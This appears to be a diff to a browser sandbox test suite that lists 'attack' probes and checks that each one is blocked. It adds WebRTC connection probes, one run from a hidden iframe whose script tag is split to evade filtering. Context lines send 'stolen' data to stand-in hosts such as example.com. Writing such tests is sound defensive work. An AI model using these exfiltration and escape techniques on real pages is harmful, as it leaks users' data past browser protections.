@@ -201,6 +201,21 @@ attack("Send data to another website", () => fetch("https://example.com/?stolen=
 attack("Send data in the address of a picture", () => loads(new Image(), "https://example.com/x.png?stolen=1"));
 attack("Send data with a beacon", () => beaconBlocked("https://beacon.example/"));
 attack("Open a connection to change documents", () => new Promise((yes, no) => { const s = new WebSocket(home.replace("http", "ws") + "live?doc=market-plan"); s.onopen = () => yes(true); s.onerror = () => no(new Error("refused")); }));
+// Connects two ends in this very page, so nothing leaves it. If the browser gives one an address to be reached at, it isn't blocked.
+const connect = () => new Promise((yes, no) => {
+  const a = new RTCPeerConnection(), b = new RTCPeerConnection();
+  a.onicecandidate = b.onicecandidate = ({ candidate }) => { if (candidate?.candidate) yes(true); };
+  a.createDataChannel("x");
+  a.createOffer().then((o) => a.setLocalDescription(o)).then(() => b.setRemoteDescription(a.localDescription)).then(() => b.createAnswer()).then((o) => b.setLocalDescription(o)).catch(no);
+});
+attack("Connect to another computer directly (WebRTC)", connect);
+attack("The same from a frame inside this one", () => new Promise((yes) => {
+  addEventListener("message", ({ data }) => { if (data === "connected") yes(true); });
+  const inner = document.createElement("iframe");
+  inner.style.display = "none";
+  inner.srcdoc = "<scr" + "ipt>(" + connect + ")().then(() => parent.postMessage('connected', '*'))</scr" + "ipt>";
+  document.body.append(inner);
+}));
 attack("Load a script from the web", () => loads(document.createElement("script"), "https://cdn.jsdelivr.net/npm/lodash@4/lodash.min.js"));
 attack("Start a worker", () => new Promise((yes, no) => { const w = new Worker(URL.createObjectURL(new Blob(["postMessage(1)"]))); w.onmessage = () => yes(true); w.onerror = () => no(new Error("refused")); }));
 attack("Take over the whole tab", () => { top.location.href = "about:blank"; return null; });
